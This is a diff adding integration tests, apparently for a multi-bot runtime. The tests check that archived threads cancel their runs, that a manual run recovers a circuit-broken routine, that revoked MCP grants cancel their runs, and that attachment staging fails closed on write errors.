+			await runtime.curateBriefingFollowup(briefing.id, "");
+			expect(store.listOpenLoops({ botId: chief.id }).find(l => l.id === c1!.loop!.id)?.status).toBe("dismissed");
+
+			// P1-44: updateThread({ archived: true }) cancels queued/active runs on that thread
+			const rootMsg = store.addMessage(cleanBot.id, "user", "Root message");
+			const { thread } = store.createBranchThread(cleanBot.id, rootMsg.id, "Branch A");
+			const gate = Promise.withResolvers<void>();
+			supervisor.gates.push(gate.promise);
+			const branchRun = await runtime.sendMessage(cleanBot.id, "Long branch work", undefined, undefined, thread.id);
+			const archived = runtime.updateThread(thread.id, { archived: true });
+			expect(archived?.archived).toBe(true);
+			gate.resolve();
+			await Bun.sleep(50);
+			const finalBranchState = store.getRun(branchRun.id)?.state;
+			expect(finalBranchState === "cancelled" || finalBranchState === "failed").toBe(true);
+
+			// F-11: Manual successful run on a circuit-broken executive track (consecutiveFailures >= 5, enabled=false) re-enables it
+			const brokenTrack = store.createRoutine(
+				{
+					botId: chief.id,
+					name: "Heartbeat Track",
+					prompt: "Check heartbeat",
+					schedule: { kind: "interval", everyMs: 3_600_000, anchor: Date.now() },
+					enabled: false,
+					track: "heartbeat",
+				},
+				null,
+			);
+			for (let i = 0; i < 5; i += 1) {
+				const failRun = store.createRun(chief.id, "routine", brokenTrack.id);
+				store.recordRoutineOutcome(brokenTrack.id, chief.id, Date.now() + i, "failed", failRun.id, Date.now() + i);
+			}
+			store.updateRoutine(brokenTrack.id, { enabled: false, nextRunAt: null });
+			expect(store.getRoutine(brokenTrack.id)?.enabled).toBe(false);
+			const manualRecoveryRun = await runtime.runRoutine(store.getRoutine(brokenTrack.id)!, null, {
+				isManualTrigger: true,
+			});
+			const waitDone = async (pred: () => boolean): Promise<void> => {
+				const deadline = Date.now() + 4_000;
+				while (Date.now() < deadline) {
+					if (pred()) return;
+					await Bun.sleep(15);
+				}
+				throw new Error("Timed out waiting for manual recovery run");
+			};
+			await waitDone(() => store.getRun(manualRecoveryRun.id)?.state === "succeeded");
+			expect(store.getRoutine(brokenTrack.id)?.enabled).toBe(true);
+			expect(store.getRoutine(brokenTrack.id)?.consecutiveFailures ?? 0).toBe(0);
+
+			// P1-34: cancelRunsForMcpGrant cancels queued/active runs bound to a revoked grant
+			const g = store.createMcpGrant({
+				name: "Revocable Grant",
+				allowedActions: ["chat"],
+				allowedBotIds: [cleanBot.id],
+			}).grant;
+			const gate2 = Promise.withResolvers<void>();
+			supervisor.gates.push(gate2.promise);
+			const mcpRun = (await mcpHandlers.askBot({
+				botId: cleanBot.id,
+				message: "Will be revoked",
+				requestId: "rev-1",
+				grantId: g.id,
+				allowedBotIds: [cleanBot.id],
+			})) as { runId: string };
+			store.revokeMcpGrant(g.id);
+			const cancelledCount = await runtime.cancelRunsForMcpGrant(g.id, "Revoked");
+			expect(cancelledCount).toBeGreaterThanOrEqual(1);
+			gate2.resolve();
+			await Bun.sleep(50);
+			expect(store.getRun(mcpRun.runId)?.state).toBe("cancelled");
+
+			// P1-50: #stageRemoteAttachments fails closed when writeFile fails for all target bots
+			supervisor.writeFile = async () => {
+				throw new Error("disk full");
+			};
+			await expect(
+				runtime.sendMessage(cleanBot.id, "Attach fail", [
+					{
+						id: "att-1",
+						kind: "file",
+						name: "doc.txt",
+						mimeType: "text/plain",
+						size: 4,
+						data: Buffer.from("test").toString("base64"),
+					},
+				]),
+			).rejects.toThrow(/Failed to stage attachment/i);
+		} finally {
+			await runtime.dispose();
+			store.close();
+			await fs.rm(tmpDir, { recursive: true, force: true });
+		}
 	});
 });
